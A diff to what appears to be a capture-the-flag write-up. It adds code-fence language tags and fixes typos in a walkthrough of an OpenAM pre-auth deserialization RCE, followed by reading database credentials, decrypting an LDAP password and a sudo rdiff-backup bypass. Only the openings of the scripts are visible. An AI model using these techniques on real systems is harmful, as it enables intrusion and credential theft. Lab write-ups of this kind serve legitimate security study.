@@ -46,12 +46,12 @@ OpenAM 16.0.5 Build a901278f65 (2026-February-04 16:06)
 OpenAM version 16.0.5 is vulnerable to CVE-2026-33439, a pre-auth RCE exploit. This exploit exists due to unsafe Java deserialization in the `jato.clientSession` HTTP parameter. It allows for unauthenticated attackers to execute arbitrary code by bypassing the `WhitelistObjectInputStream` mitigation that was applied for the earlier CVE-2021-35464 exploit.
 
 To exploit this, I first needed to find an entry point. While looking through the source code of the `/openam/ui/PWResetUserValidation`, I found a hidden input that seemed like an entry point:
-```
+```html
 <input type="hidden" name="jato.pageSession" value="rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUH2sHDFmDRAwACRgAKbG9hZEZhY3RvckkACXRocmVzaG9sZHhwP0AAAAAAAAx3CAAAABAAAAABdAAFb3JnRE50ABRkYz1tYW5hZ2VtZW50LGRjPWh0Yng=">
 ```
 
 With an entry point found, I wrote the following script to test the exploit. Since the `jato.pageSession` parameter did not work, I tried something a little different and used `jato.clientSession`:
-```
+```python
 #!/usr/bin/env python3
 import requests
 import sys
@@ -154,7 +154,7 @@ class DB extends DBmysql {
 }
 ```
 
-Using these credentials, I signed into the SQL database. Remembering from earlier that there was an open port for an LDAP service, I targetted information regarding that.
+Using these credentials, I signed into the SQL database. Remembering from earlier that there was an open port for an LDAP service, I targeted information regarding that.
 
 The SQL database contained a table named `glpi_authldaps`. Looking into that table revealed an encrypted password:
 ```
@@ -173,7 +173,7 @@ config_db.php  glpicrypt.key  oauth.pem  oauth.pub
 ```
 
 Now that I had the encryption key and the password, I wrote a simple python script to decrypt the password:
-```
+```python
 import base64
 import nacl.bindings
 
@@ -238,7 +238,7 @@ options:
   -V, --version         [opt] output the rdiff-backup version and exit
 ```
 
-This argument allows an atlternative command to be called, so the next thing I tried was using that argument to bypass the `--restrict-path` restriction from the `sudo -l` output.
+This argument allows an alternative command to be called, so the next thing I tried was using that argument to bypass the `--restrict-path` restriction from the `sudo -l` output.
 
 After trying a couple of different times, I couldnt get a reliable output. So instead of wasting time with manual commands, I wrote the following script to do it easily:
 ```
